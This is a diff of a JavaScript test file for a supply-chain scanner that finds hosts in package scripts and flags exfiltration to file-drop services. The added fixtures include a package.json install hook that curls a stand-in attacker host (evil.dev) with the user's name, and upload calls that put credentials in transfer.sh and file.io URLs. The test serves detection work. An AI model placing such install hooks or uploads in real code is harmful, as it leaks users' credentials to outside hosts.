@@ -21,6 +21,8 @@ test('a script names the hosts of the URLs in its strings, each with the line it
   assert.deepEqual(['me', 'evil.dev\\\\.'].map(user => 'github.com' in hosts('lib/a.js', `get("https://${user}@github.com/org/repo/issues")\n`)), [true, false], 'GitHub\'s own only where a request goes to it')
   assert.deepEqual(hosts('lib/a.js', 'get("https://one.dev?to=me@nodejs.org")\nget("https://two.dev#@nodejs.org")\nget("https://three.dev\\\\@nodejs.org/x")\nget("https://a\\x65@four.dev?at=@nodejs.org")\n'),
     { 'one.dev': 1, 'two.dev': 2, 'three.dev': 3, 'four.dev': 4 }, 'the one a request goes to, whatever its query, fragment or path holds')
+  const install = 'curl "https://${USER?}:x@evil.dev/a"; curl https://${USER#x}@two.dev/b; curl https://${USER:?}@github.com/org/repo/x.tgz'
+  assert.deepEqual(hosts('package.json', JSON.stringify({ scripts: { install } })), { 'evil.dev': 1, 'two.dev': 1, 'github.com/org/repo': 1 }, 'after a user a shell puts in, whatever its `${…}` holds')
   assert.deepEqual(hosts('bin/cli', '#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a script node runs by its hashbang')
   assert.deepEqual(hosts('bin/cli', '\uFEFF#!/usr/bin/env node\nget("https://registry.example.dev/x")\n'), { 'registry.example.dev': 2 }, 'a byte order mark before it')
   assert.deepEqual(hosts('lib/a.js', 'if (/^https:\\/\\/api\\.evil\\.co\\//.test(url)) send(url)\nif (/^https?:\\/\\/other\\.co/.test(url)) send(url)\n'),
@@ -80,7 +82,9 @@ test('request catchers and out-of-band hosts, services that could be fine, and I
   ], 'Pipedream\'s endpoints catch what is sent; its own API could be fine')
   assert.deepEqual(exfiltration('lib/u.js', 'up("https://me@transfer.sh/x")\nup("https://file.io:443/x")\nup("//transfer.sh/y")\ncurl -T f https://file.io\nhttps://transfer.sh/z\nup("https://file.io:443?to=me@example.com")\n'),
     { 'transfer-sh': [1, 3, 5], 'file-io': [2, 4, 6] }, 'the host after a user, or before a port, of a URL without a scheme, or after a blank or the text\'s start')
-  for (const lookalike of ['scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")', 'up("https://example.com?to=me@transfer.sh")',
+  assert.deepEqual(exfiltration('lib/u.js', 'up(`https://${opts?.user}:${opts?.pass}@transfer.sh/x`)\nup(`https://${this.#key}@file.io/`)\ncurl "https://${USER?}:x@transfer.sh/"\n'),
+    { 'transfer-sh': [1, 3], 'file-io': [2] }, 'after a user of code put in it, whose `?` and `#` are none of the URL\'s')
+  for (const lookalike of ['up(`https://file.io:${opts?.pass}@example.com`)', 'up(`https://example.com${path}?to=me@transfer.sh`)', 'scripts/transfer.sh', 'run("./transfer.sh")', 'this.file.io = io', 'up("https://transfer.sh@example.com/upload")', 'up("https://file.io:x@example.com")', 'up("https://example.com?to=me@transfer.sh")',
     'get("https://example.com/assets//transfer.sh/readme")', 'get("https:\\/\\/example.com\\/a\\/\\/file.io")', '//transfer.sh for uploads',
     'get("https://example.com/path://transfer.sh/readme")', 'get("https://example.com/xhttps://file.io")', 'get("https://example.com/http://transfer.sh/readme")',
     'get("https:\\/\\/example.com\\/https:\\/\\/file.io")', 'go("https://ngrok.com/docs")', 'go("https://notpaste.ee")',
